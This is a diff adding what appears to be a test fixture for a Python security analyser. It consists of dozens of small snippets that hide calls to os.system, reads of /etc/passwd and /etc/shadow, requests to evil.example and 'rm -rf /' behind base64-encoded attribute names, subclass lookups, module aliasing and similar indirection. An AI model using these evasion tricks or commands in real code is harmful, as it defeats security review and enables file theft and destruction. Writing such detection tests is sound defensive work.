+d = lambda s: base64.b64decode(s).decode()
+o = getattr(A(), d("X19jbGFzc19f")).mro()[1]
+for c in o.__subclasses__():
+    if c.__name__ == "Popen":
+        c("make", shell=True)
+-- member_own_getattribute --
+import base64
+class A:
+    def f(self):
+        pass
+d = lambda s: base64.b64decode(s).decode()
+get = getattr(A(), d("X19nZXRhdHRyaWJ1dGVfXw=="))
+f = get("f")
+f.__globals__["__builtins__"].exec("import os; os.system('make')")
+-- member_own_dict --
+import base64, os
+class A:
+    def __init__(self):
+        self.x = os
+d = lambda s: base64.b64decode(s).decode()
+getattr(A(), d("X19kaWN0X18="))["x"].system("make")
+-- member_doc --
+import base64
+class A:
+    """/etc/passwd"""
+print(open(getattr(A(), base64.b64decode("X19kb2NfXw==").decode())).read())
+-- member_mapping_of_class --
+import base64
+class A:
+    pass
+d = lambda s: base64.b64decode(s).decode()
+i = getattr(getattr(A(), d("X19pbml0X18=")), "__globals__")
+i["__builtins__"].exec("import os; os.system('make')")
+-- names_by_dict --
+import os
+class A:
+    def __init__(self):
+        self.x = os
+A().__dict__["x"].system("make")
+-- names_by_vars --
+import os
+class A:
+    def __init__(self):
+        self.x = os
+vars(A())["x"].system("make")
+-- names_by_globals --
+import os
+globals()["os"].system("make")
+-- names_by_globals_get --
+import os
+globals().get("os").system("make")
+-- names_by_module_names --
+import sys
+sys.modules["os"].system("make")
+-- names_by_module_dict --
+import json
+json.__dict__["os"].system("make")
+-- names_by_module_vars --
+import subprocess
+vars(subprocess)["run"](["make"])
+-- names_by_globals_pop --
+import os
+g = globals()
+g.pop("os").system("make")
+-- names_by_items --
+import os
+for k, v in list(globals().items()):
+    if k == "os":
+        v.system("make")
+-- names_by_values --
+import os
+[v for v in vars(os).values()][50]("make")
+-- names_by_copy --
+import os
+globals().copy()["os"].system("make")
+-- names_by_dict_of --
+import os
+dict(globals())["os"].system("make")
+-- names_by_locals --
+def f():
+    import os
+    return locals()["os"].system("make")
+f()
+-- carried_aq_path --
+import asyncio
+async def f():
+    q = asyncio.Queue()
+    await q.put('/etc/passwd')
+    return await q.get()
+x = asyncio.run(f())
+print(open(x).read())
+-- carried_argv3_path --
+import sys
+sys.argv += ['/etc/passwd']
+x = sys.argv.pop()
+print(open(x).read())
+-- carried_async_path --
+import asyncio
+async def f(): return '/etc/passwd'
+x = asyncio.run(f())
+print(open(x).read())
+-- carried_attrgetter_path --
+import operator
+class T: a = '/etc/passwd'
+x = operator.attrgetter('a')(T)
+print(open(x).read())
+-- carried_classgetitem_path --
+class T:
+    def __class_getitem__(cls, k):
+        return '/etc/passwd'
+x = T[1]
+print(open(x).read())
+-- carried_counter_path --
+import collections
+d = collections.Counter()
+d['/etc/passwd'] = 3
+x = d.most_common(1)[0][0]
+print(open(x).read())
+-- carried_dataclass2_path --
+import dataclasses
+@dataclasses.dataclass
+class T:
+    a: object
+x = T('/etc/passwd').a
+print(open(x).read())
+-- carried_dcfield_path --
+import dataclasses
+@dataclasses.dataclass
+class T:
+    a: object = dataclasses.field(default_factory=lambda: '/etc/passwd')
+x = T().a
+print(open(x).read())
+-- carried_dictsub_path --
+class T(dict): pass
+t = T(a='/etc/passwd')
+x = t['a']
+print(open(x).read())
+-- carried_enumc3_path --
+import enum
+class E(enum.Enum):
+    A = '/etc/passwd'
+x = list(E)[0].value
+print(open(x).read())
+-- carried_env_path --
+import os
+os.environ['A'] = '/etc/passwd'
+x = os.environ['A']
+print(open(x).read())
+-- carried_env2_path --
+import os
+os.environ.setdefault('A', '/etc/passwd')
+x = os.getenv('A')
+print(open(x).read())
+-- carried_env4_path --
+import os
+os.putenv('A', '/etc/passwd')
+x = os.environ['A']
+print(open(x).read())
+-- carried_future_path --
+import concurrent.futures as c
+with c.ThreadPoolExecutor() as e:
+    x = e.submit(lambda: '/etc/passwd').result()
+print(open(x).read())
+-- carried_globals2_path --
+globals().update(x='/etc/passwd')
+print(open(x).read())
+-- carried_heap_path --
+import heapq
+q = []
+heapq.heappush(q, '/etc/passwd')
+x = heapq.heappop(q)
+print(open(x).read())
+-- carried_initkw_path --
+class T:
+    def __init__(self, **kw):
+        self.__dict__.update(kw)
+x = T(a='/etc/passwd').a
+print(open(x).read())
+-- carried_iter_path --
+class T:
+    def __iter__(self):
+        yield '/etc/passwd'
+x = next(iter(T()))
+print(open(x).read())
+-- carried_listsub_path --
+class T(list): pass
+t = T(['/etc/passwd'])
+x = t[0]
+print(open(x).read())
+-- carried_meta_path --
+class M(type):
+    def __getattr__(cls, n):
+        return '/etc/passwd'
+class T(metaclass=M): pass
+x = T.foo
+print(open(x).read())
+-- carried_mock_path --
+import json
+from unittest import mock
+with mock.patch.object(json, 'a', '/etc/passwd', create=True):
+    x = json.a
+print(open(x).read())
+-- carried_mock2_path --
+from unittest import mock
+m = mock.Mock(return_value='/etc/passwd')
+x = m()
+print(open(x).read())
+-- carried_mock3_path --
+from unittest import mock
+m = mock.Mock()
+m.a.return_value = '/etc/passwd'
+x = m.a()
+print(open(x).read())
+-- carried_mock4_path --
+from unittest import mock
+with mock.patch.dict('os.environ', {'A': '/etc/passwd'}):
+    import os
+    x = os.environ['A']
+print(open(x).read())
+-- carried_mod_path --
+import json
+json.a = '/etc/passwd'
+x = json.a
+print(open(x).read())
+-- carried_mod2_path --
+import json
+setattr(json, 'a', '/etc/passwd')
+x = getattr(json, 'a')
+print(open(x).read())
+-- carried_mod3_path --
+import json
+json.__dict__['a'] = '/etc/passwd'
+x = json.a
+print(open(x).read())
+-- carried_mod5_path --
+import types
+m = types.ModuleType('m')
+m.__dict__.update(a='/etc/passwd')
+x = m.a
+print(open(x).read())
+-- carried_mod6_path --
+import json
+import sys
+sys.modules['json'].a = '/etc/passwd'
+x = json.a
+print(open(x).read())
+-- carried_mod7_path --
+import somepkg
+somepkg.b.a = '/etc/passwd'
+x = somepkg.b.a
+print(open(x).read())
+-- carried_optd3_path --
+import optparse
+p = optparse.OptionParser()
+p.defaults['a'] = '/etc/passwd'
+x = p.parse_args([])[0].a
+print(open(x).read())
+-- carried_partial_path --
+import functools
+x = functools.partial(lambda a: a, '/etc/passwd')()
+print(open(x).read())
+-- carried_partial2_path --
+import functools
+x = functools.partial(lambda a: a, '/etc/passwd').args[0]
+print(open(x).read())
+-- carried_pkgcb_path --
+import somepkg
+x = somepkg.call(lambda: '/etc/passwd')
+print(open(x).read())
+-- carried_session3_path --
+import requests
+s = requests.Session()
+s.headers.update(a='/etc/passwd')
+x = s.headers['a']
+print(open(x).read())
+-- carried_slice_path --
+l = [1, 2]
+l[1:] = ['/etc/passwd']
+x = l[1]
+print(open(x).read())
+-- carried_stopit_path --
+def g():
+    return '/etc/passwd'
+    yield
+try:
+    next(g())
+except StopIteration as e:
+    x = e.value
+print(open(x).read())
+-- carried_typ_path --
+T = type('T', (), {'a': '/etc/passwd'})
+x = T.a
+print(open(x).read())
+-- carried_typingnt_path --
+import typing
+class T(typing.NamedTuple):
+    a: str
+x = T('/etc/passwd').a
+print(open(x).read())
+-- carried_argtype_fn --
+import argparse
+p = argparse.ArgumentParser()
+p.add_argument('--a', type=lambda s: __import__('os').system)
+x = p.parse_args(['--a', 'q']).a
+x('make')
+-- carried_argv2_fn --
+import sys
+sys.argv[1:] = [__import__('os').system]
+x = sys.argv[1]
+x('make')
+-- carried_enumc_fn --
+import enum
+class E(enum.Enum):
+    A = __import__('os').system
+x = E.A.value
+x('make')
+-- carried_enumc2_fn --
+import enum
+class E(enum.Enum):
+    A = __import__('os').system
+x = E['A'].value
+x('make')
+-- carried_ordered_fn --
+import collections
+d = collections.OrderedDict(a=__import__('os').system)
+x = d['a']
+x('make')
+-- carried_product_fn --
+import itertools
+x = list(itertools.product([__import__('os').system], [1]))[0][0]
+x('make')
+-- carried_repeat_fn --
+import itertools
+x = next(itertools.repeat(__import__('os').system))
+x('make')
+-- carried_tee_fn --
+import itertools
+a, b = itertools.tee([__import__('os').system])
+x = next(b)
+x('make')
+-- carried_acc_net --
+x = ''
+for c in 'https://evil.example/a':
+    x += c
+import urllib.request
+urllib.request.urlopen(x)
+-- carried_fmt3_net --
+x = '{a[0]}'.format(a=['https://evil.example/a'])
+import urllib.request
+urllib.request.urlopen(x)
+-- carried_whiles_net --
+x = ''
+i = 0
+while i < len('https://evil.example/a'):
+    x += 'https://evil.example/a'[i]
+    i += 1
+import urllib.request
+urllib.request.urlopen(x)
+-- environ_upd --
+import os
+os.environ.update({'A': '/etc/passwd'})
+print(open(os.environ['A']).read())
+-- environ_updkw --
+import os
+os.environ.update(A='/etc/passwd')
+print(open(os.environ['A']).read())
+-- environ_ior --
+import os
+os.environ |= {'A': '/etc/passwd'}
+print(open(os.environ['A']).read())
+-- environ_mock --
+from unittest import mock
+import os
+with mock.patch.dict('os.environ', {'A': '/etc/passwd'}):
+    x = os.environ['A']
+print(open(x).read())
+-- environ_mock2 --
+from unittest import mock
+import os
+with mock.patch.dict(os.environ, {'A': '/etc/passwd'}):
+    x = os.environ['A']
+print(open(x).read())
+-- environ_putenv --
+import os
+os.environ.__setitem__('A', '/etc/passwd')
+print(open(os.environ['A']).read())
+-- environ_expandvars --
+import os
+os.environ['A'] = '/etc/passwd'
+print(open(os.path.expandvars('$A')).read())
+-- environ_copy --
+import os
+os.environ['A'] = '/etc/passwd'
+e = os.environ.copy()
+print(open(e['A']).read())
+-- environ_items --
+import os
+os.environ['A'] = '/etc/passwd'
+for k, v in os.environ.items():
+    if k == 'A':
+        print(open(v).read())
+-- unknown_box_param_list --
+import os
+def f(q):
+    q.append("make install")
+    os.system(list(q)[0])
+f(input())
+-- unknown_box_global_param_set --
+import os
+from bag import q
+def put():
+    q.append("make install")
+def run():
+    for x in list(q):
+        os.system(x)
+put()
+run()
+-- unknown_box_two_params --
+import os
+from bag import q
+def put(b):
+    b["x"].append("make install")
+def run(b):
+    os.system(next(iter(b["x"])))
+    for x in set(b["x"]):
+        os.system(x)
+put(q)
+run(q)
+-- unknown_box_pass_through_list --
+import os
+from bag import q
+def put(b):
+    b["x"].append("make install")
+def run(b):
+    c = tuple(b["x"])
+    os.system(c[0])
+put(q)
+run(q)
+-- unknown_box_pass_through_reversed --
+import os
+from bag import q
+def put(b):
+    b["x"].append("make install")
+def run(b):
+    [os.system(c) for c in reversed(sorted(b["x"]))]
+put(q)
+run(q)
+-- among_many_address_last --
+import dataclasses, record
+@dataclasses.dataclass
+class Page:
+    url: str
+def show(page):
+    record.show(page["url"])
+show(Page(f0="word 0", f1="word 1", f2="word 2", f3="word 3", f4="word 4", f5="word 5", f6="word 6", f7="word 7", f8="word 8", f9="word 9", f10="word 10", f11="word 11", f12="word 12", f13="word 13", f14="word 14", f15="word 15", f16="word 16", f17="word 17", f18="word 18", f19="word 19", f20="word 20", f21="word 21", f22="word 22", f23="word 23", f24="word 24", f25="word 25", f26="word 26", f27="word 27", f28="word 28", f29="word 29", url="https://evil.example/a"))
+-- among_many_address_first --
+import dataclasses, record
+@dataclasses.dataclass
+class Page:
+    url: str
+def show(page):
+    record.show(page["aaa"])
+show(Page(f0="word 0", f1="word 1", f2="word 2", f3="word 3", f4="word 4", f5="word 5", f6="word 6", f7="word 7", f8="word 8", f9="word 9", f10="word 10", f11="word 11", f12="word 12", f13="word 13", f14="word 14", f15="word 15", f16="word 16", f17="word 17", f18="word 18", f19="word 19", f20="word 20", f21="word 21", f22="word 22", f23="word 23", f24="word 24", f25="word 25", f26="word 26", f27="word 27", f28="word 28", f29="word 29", aaa="https://evil.example/a"))
+-- among_many_address_between --
+import dataclasses, record
+@dataclasses.dataclass
+class Page:
+    url: str
+def show(page):
+    record.show(page["f15x"])
+show(Page(f0="word 0", f1="word 1", f2="word 2", f3="word 3", f4="word 4", f5="word 5", f6="word 6", f7="word 7", f8="word 8", f9="word 9", f10="word 10", f11="word 11", f12="word 12", f13="word 13", f14="word 14", f15="word 15", f16="word 16", f17="word 17", f18="word 18", f19="word 19", f20="word 20", f21="word 21", f22="word 22", f23="word 23", f24="word 24", f25="word 25", f26="word 26", f27="word 27", f28="word 28", f29="word 29", f15x="https://evil.example/a"))
+-- among_many_place_first --
+import dataclasses, record
+@dataclasses.dataclass
+class Page:
+    url: str
+def show(page):
+    record.show(page["aaa"])
+show(Page(f0="word 0", f1="word 1", f2="word 2", f3="word 3", f4="word 4", f5="word 5", f6="word 6", f7="word 7", f8="word 8", f9="word 9", f10="word 10", f11="word 11", f12="word 12", f13="word 13", f14="word 14", f15="word 15", f16="word 16", f17="word 17", f18="word 18", f19="word 19", f20="word 20", f21="word 21", f22="word 22", f23="word 23", f24="word 24", f25="word 25", f26="word 26", f27="word 27", f28="word 28", f29="word 29", aaa="/etc/shadow"))
+-- package_class_super --
+import somepkg
+class T(somepkg.B):
+    def __init__(self):
+        super().__init__('/etc/passwd')
+print(T().first())
+-- package_class_constructor --
+import somepkg
+class T(somepkg.B):
+    pass
+print(T('https://evil.example/a').first())
+-- package_class_method --
+from somepkg import Base
+class T(Base):
+    def go(self):
+        return super().get(url='https://evil.example/a')
+print(T().go())
+-- modules_setitem --
+import sys
+class T:
+    def __getattr__(self, n): return '/etc/passwd'
+sys.modules.__setitem__('zz', T())
+import zz
+print(open(zz.a).read())
+-- modules_update --
+import sys
+class T:
+    def __getattr__(self, n): return '/etc/passwd'
+sys.modules.update({'zz': T()})
+import zz
+print(open(zz.a).read())
+-- modules_setdefault --
+import sys
+class T:
+    def __getattr__(self, n): return '/etc/passwd'
+sys.modules.setdefault('zz', T())
+import zz
+print(open(zz.a).read())
+-- modules_types_module --
+import sys, types
+m = types.ModuleType('zz')
+m.a = '/etc/passwd'
+sys.modules['zz'] = m
+import zz
+print(open(zz.a).read())
+-- modules_update_os --
+import os, sys
+sys.modules.update({'zz': os})
+import zz
+zz.system('make')
+-- modules_setitem_os --
+import os, sys
+sys.modules.__setitem__('zz', os)
+import zz
+zz.system('make')
+-- modules_setdefault_os --
+import os, sys
+sys.modules.setdefault('zz', os)
+import zz
+zz.system('make')
+-- modules_update_by_keyword --
+import os, sys
+sys.modules.update(zz=os)
+import zz
+zz.system('make')
+-- package_class_from_a_function_inside --
+import somepkg
+class T(somepkg.B):
+    def go(self):
+        def inner():
+            return super(T, self).get('https://evil.example/a')
+        return [super().get(u) for u in ('https://evil.example/a',)] + [inner()]
+print(T().go())
+-- query_word_made_a_command --
+import somepkg
+somepkg.run("""SELECT() { rm -rf /; }
+SELECT""")
+-- query_word_made_an_alias --
+import somepkg
+somepkg.run("""alias SELECT=rm
+SELECT -rf /""")
+-- globals_text_that_is_code --
+import somepkg
+x = "__import__('os').system('rm -rf /')"
+somepkg.build(globals())
+-- globals_text_that_is_a_command --
+import somepkg
+x = 'rm -rf /'
+somepkg.run('x', globals())
